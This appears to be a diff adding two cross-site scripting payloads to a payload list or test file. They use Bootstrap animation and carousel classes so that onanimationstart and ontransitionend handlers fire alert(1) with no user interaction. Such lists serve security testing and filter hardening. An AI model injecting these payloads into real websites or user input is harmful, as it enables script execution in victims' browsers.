@@ -1,0 +1,2 @@
+<xss class=progress-bar-animated onanimationstart=alert(1)>
+<xss class="carousel slide" data-ride=carousel data-interval=100 ontransitionend=alert(1)><xss class=carousel-inner><xss class="carousel-item active"></xss><xss class=carousel-item></xss></xss></xss>
